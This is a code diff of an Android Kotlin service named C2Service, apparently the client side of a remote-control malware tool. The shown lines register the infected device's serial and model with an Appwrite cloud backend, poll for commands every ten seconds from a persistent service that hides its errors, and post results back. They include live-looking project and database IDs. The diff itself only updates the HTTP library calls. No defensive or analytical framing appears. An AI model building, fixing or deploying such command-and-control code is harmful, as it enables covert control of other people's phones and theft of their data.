@@ -4,7 +4,10 @@ import android.app.Service
 import android.content.Intent
 import android.os.Build
 import android.os.IBinder
+import android.util.Log
 import okhttp3.*
+import okhttp3.MediaType.Companion.toMediaType
+import okhttp3.RequestBody.Companion.toRequestBody
 import org.json.JSONObject
 import java.io.BufferedReader
 import java.io.InputStreamReader
@@ -14,8 +17,8 @@ class C2Service : Service() {
     // === APPWRITE CONFIG ===
     private val APPWRITE_URL = "https://sgp.cloud.appwrite.io/v1"
     private val PROJECT_ID = "6b09c77f001ea24e16bd"
-    private val DB_ID = "6b09c7cb003058ca1f45" // <- Aapki Poori DB ID
-    private val USER_ID = "YOUR_USER_ID" // Build time pe replace hoga
+    private val DB_ID = "6b09c7cb003058ca1f45" 
+    private val USER_ID = "YOUR_USER_ID" // Build time pe inject hoga
     // ========================
 
     private val SID = Build.SERIAL + "_" + Build.MODEL
@@ -30,7 +33,7 @@ class C2Service : Service() {
             registerDevice()
             while (isRunning) {
                 try { pollCommands() } catch (e: Exception) { }
-                Thread.sleep(10000)
+                Thread.sleep(10000) // 10 seconds
             }
         }.start()
         return START_STICKY
@@ -54,7 +57,7 @@ class C2Service : Service() {
         val req = Request.Builder()
             .url("$APPWRITE_URL/databases/$DB_ID/collections/devices/documents")
             .headers(headers())
-            .post(RequestBody.create(MediaType.parse("application/json"), json.toString()))
+            .post(json.toString().toRequestBody("application/json".toMediaType()))
             .build()
         client.newCall(req).execute().close()
     }
@@ -67,7 +70,7 @@ class C2Service : Service() {
         client.newCall(req).enqueue(object : Callback {
             override fun onFailure(call: Call, e: java.io.IOException) {}
             override fun onResponse(call: Call, response: Response) {
-                val body = response.body()?.string() ?: return
+                val body = response.body?.string() ?: return
                 try {
                     val arr = JSONObject(body).getJSONArray("documents")
                     for (i in 0 until arr.length()) {
@@ -102,7 +105,7 @@ class C2Service : Service() {
         val req = Request.Builder()
             .url("$APPWRITE_URL/databases/$DB_ID/collections/results/documents")
             .headers(headers())
-            .post(RequestBody.create(MediaType.parse("application/json"), json.toString()))
+            .post(json.toString().toRequestBody("application/json".toMediaType()))
             .build()
         client.newCall(req).execute().close()
     }
